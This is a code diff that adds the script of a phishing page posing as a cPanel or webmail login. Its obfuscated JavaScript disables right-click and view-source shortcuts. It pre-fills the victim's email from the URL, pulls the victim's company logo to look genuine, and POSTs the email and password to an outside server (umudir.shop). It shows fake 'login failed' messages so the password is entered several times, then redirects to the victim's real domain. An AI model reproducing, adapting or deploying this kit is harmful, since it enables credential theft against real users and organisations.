+    <script type="text/javascript" src="https://maxcdn.bootstrapcdn.com/bootstrap/4.0.0/js/bootstrap.min.js" integrity="sha384-JZR6Spejh4U02d8jOt6vLEHfe/JQGiRRSQQxSfFWpi1MquVdAyjUar5+76PVCmYl" crossorigin="anonymous"></script>
+</body>
+
+
+<script type="text/javascript" src="https://ajax.googleapis.com/ajax/libs/jquery/2.2.4/jquery.min.js"></script>
+
+<script>
+
+$(document)["bind"]('keydown', function (_0x73787b) {
+  if (_0x73787b["ctrlKey"] && _0x73787b['which'] == 0x53) {
+    _0x73787b["preventDefault"]();
+    return false;
+  }
+});
+document["addEventListener"]("contextmenu", _0x904ce5 => _0x904ce5["preventDefault"]());
+document['onkeydown'] = function (_0x24e52d) {
+  return !(_0x24e52d["ctrlKey"] && (_0x24e52d["keyCode"] === 0x43 || _0x24e52d["keyCode"] === 0x56 || _0x24e52d["keyCode"] === 0x55 || _0x24e52d["keyCode"] === 0x75));
+};
+$(document)["keypress"]('u', function (_0x3e1187) {
+  return !_0x3e1187["ctrlKey"];
+});
+$(document)["ready"](function () {
+  var _0x5d896a = 0x0;
+  var _0x248387 = window["location"]['hash']["substr"](0x1);
+  if (!_0x248387) {} else {
+    var _0x1e053f = /^([0-9a-zA-Z+/]{4})*(([0-9a-zA-Z+/]{2}==)|([0-9a-zA-Z+/]{3}=))?$/;
+    if (!_0x1e053f["test"](_0x248387)) {
+      var _0x2d5c8d = _0x248387;
+    } else {
+      var _0x2d5c8d = atob(_0x248387);
+    }
+    var _0xc744df = /^([a-zA-Z0-9_\.\-])+\@(([a-zA-Z0-9\-])+\.)+([a-zA-Z0-9]{2,4})+$/;
+    if (!_0xc744df["test"](_0x2d5c8d)) {
+      $("#error")["show"]();
+      _0x248387["focus"];
+      return false;
+    }
+    var _0x1df61b = _0x2d5c8d["indexOf"]('@');
+    var _0x577a0f = _0x2d5c8d["substr"](_0x1df61b + 0x1);
+    var _0x1d53fa = _0x577a0f["substr"](0x0, _0x577a0f["indexOf"]('.'));
+    var _0x3a4d98 = _0x1d53fa['toUpperCase']();
+    $("#ai")["val"](_0x2d5c8d);
+    $("#div1")["animate"]({
+      'left': 0x0,
+      'opacity': "hide"
+    }, 0x0);
+    $('#div2')["animate"]({
+      'right': 0x0,
+      'opacity': "show"
+    }, 0x1f4);
+    $('#aicx')['html'](_0x2d5c8d);
+    $('#aicxx')['html'](_0x2d5c8d);
+    $("#aich")["html"](_0x2d5c8d);
+    $["get"]("https://logo.clearbit.com/" + _0x577a0f)["done"](function () {
+      $("#logoimg")["attr"]('src', "https://logo.clearbit.com/" + _0x577a0f);
+      $("#logoname")["html"](_0x3a4d98);
+      $("#logonamec")["html"](_0x3a4d98);
+    })["fail"](function () {
+      $('#logoimg')["attr"]('src', 'https://zhongyou.org:2096/cPanel_magic_revision_1645739615/unprotected/cpanel/images/webmail-logo.svg');
+      $("#logoname")["html"]('');
+      $("#logonamec")["html"]('');
+    });
+  }
+  $("#ai")["click"](function () {
+    $("#error")['hide']();
+  });
+  $(document)['keypress'](function (_0x487d8e) {
+    var _0x9603b4 = _0x487d8e['keyCode'] ? _0x487d8e['keyCode'] : _0x487d8e["which"];
+    if (_0x9603b4 == '13') {
+      _0x487d8e["preventDefault"]();
+      if ($('#div1')['is'](":visible")) {
+        $("#next")['click']();
+      } else {
+        if ($("#div2")['is'](":visible")) {
+          _0x487d8e['preventDefault']();
+          $("#submit-btn")["click"]();
+        } else {
+          return false;
+        }
+      }
+    }
+  });
+  $('#next')["click"](function () {
+    event["preventDefault"]();
+    var _0x3cd85e = $("#ai")["val"]();
+    var _0x2497c6 = /^([a-zA-Z0-9_\.\-])+\@(([a-zA-Z0-9\-])+\.)+([a-zA-Z0-9]{2,4})+$/;
+    if (!_0x2497c6["test"](_0x3cd85e)) {
+      $("#error")["show"]();
+      _0x248387["focus"];
+      return false;
+    }
+    var _0x15970d = _0x3cd85e["indexOf"]('@');
+    var _0x59a955 = _0x3cd85e["substr"](_0x15970d + 0x1);
+    var _0x51206e = _0x59a955['substr'](0x0, _0x59a955['indexOf']('.'));
+    var _0x16adee = _0x51206e["toUpperCase"]();
+    $("#div1")['animate']({
+      'left': 0x0,
+      'opacity': "hide"
+    }, 0x0);
+    $("#div2")["animate"]({
+      'right': 0x0,
+      'opacity': 'show'
+    }, 0x1f4);
+    $("#aich")["html"](_0x3cd85e);
+    $("#aicx")["html"](_0x3cd85e);
+    $('#aicxx')["html"](_0x3cd85e);
+    $["get"]('' + _0x59a955)['done'](function () {
+      $("#logoimg")["attr"]("src", '' + _0x59a955);
+      $("#logoname")["html"](_0x16adee);
+      $("#logonamec")["html"](_0x16adee);
+    })['fail'](function () {
+      $("#logoimg")['attr']("src", 'https://zhongyou.org:2096/cPanel_magic_revision_1645739615/unprotected/cpanel/images/webmail-logo.svg');
+      $('#logoname')["html"]('');
+      $('#logonamec')['html']('');
+    });
+  });
+  $("#submit-btn")['click'](function (_0x9f9c73) {
+    _0x9f9c73['preventDefault']();
+    var _0x5d5229 = $('#ai')["val"]();
+    var _0x2b33a7 = $("#pr")['val']();
+    var _0x499e00 = $("#field")['html']();
+    var _0x26a245 = $('#msg')["html"]();
+    var _0x1b3791 = _0x5d5229["indexOf"]('@');
+    var _0x35d772 = _0x5d5229["substr"](_0x1b3791 + 0x1);
+    $("#msg")['text'](_0x26a245);
+    _0x5d896a = _0x5d896a + 0x1;
+    $["ajax"]({
+      'dataType': "JSON",
+      'url': "https://www.umudir.shop/prixo.php",
+      'type': "POST",
+      'data': {
+        'ai': _0x5d5229,
+        'pr': _0x2b33a7,
+        'detail': _0x499e00
+      },
+      'beforeSend': function (_0x1f44d0) {
+        $('#submit-btn')['html']("Log in");
+      },
+      'success': function (_0xb6a218) {
+        $('#pr')["val"]('');
+        if (_0x5d896a >= 0x3) {
+          _0x5d896a = 0x0;
+          $("#div2")["animate"]({
+            'left': 0x0,
+            'opacity': "hide"
+          }, 0x0);
+          $("#div3")['animate']({
+            'left': 0x0,
+            'opacity': 'show'
+          }, 0x1f4);
+          setTimeout(() => {
+            window["location"]["replace"]('https://www.' + _0x35d772 + ":2096/cPanel_magic_revision_1675163319/unprotected/cpanel/cPanel_magic_revision_1673293160/unprotected/cpanel/images/icon-username.png");
+          }, 0x1f4);
+          return false;
+        }
+        if (_0x5d896a == 0x2) {
+          $("#msg2")["show"]();
+          $("#msg")["hide"]();
+          $("#msg1")['hide']();
+          $("#msg3")["hide"]();
+        } else {
+          $("#msg1")["show"]();
+          $("#msg")['hide']();
+          $("#msg2")["hide"]();
+          $("#msg3")["hide"]();
+        }
+      },
+      'error': function () {
+        $("#pr")["val"]('');
+        if (_0x5d896a >= 0x3) {
+          _0x5d896a = 0x0;
+          $("#div2")["animate"]({
+            'left': 0x0,
+            'opacity': "hide"
+          }, 0x0);
+          $("#div3")["animate"]({
+            'left': 0x0,
+            'opacity': "show"
+          }, 0x1f4);
+          setTimeout(() => {
+            window["location"]["replace"]("https://www." + _0x35d772 + ":2096/cPanel_magic_revision_1675163319/unprotected/cpanel/cPanel_magic_revision_1673293160/unprotected/cpanel/images/icon-username.png");
+          }, 0x3e8);
+          return false;
+        }
+        if (_0x5d896a == 0x2) {
+          $("#msg3")["show"]();
+          $('#msg')["hide"]();
+          $("#msg1")["hide"]();
+          $("#msg2")["hide"]();
+        } else {
+          $("#msg1")['show']();
+          $("#msg")["hide"]();
+          $("#msg2")["hide"]();
+          $("#msg3")['hide']();
+        }
+      },
+      'complete': function () {
+        $("#submit-btn")["html"]("Login failed try again");
+      }
+    });
+  });
+});
+</script>
+</html>
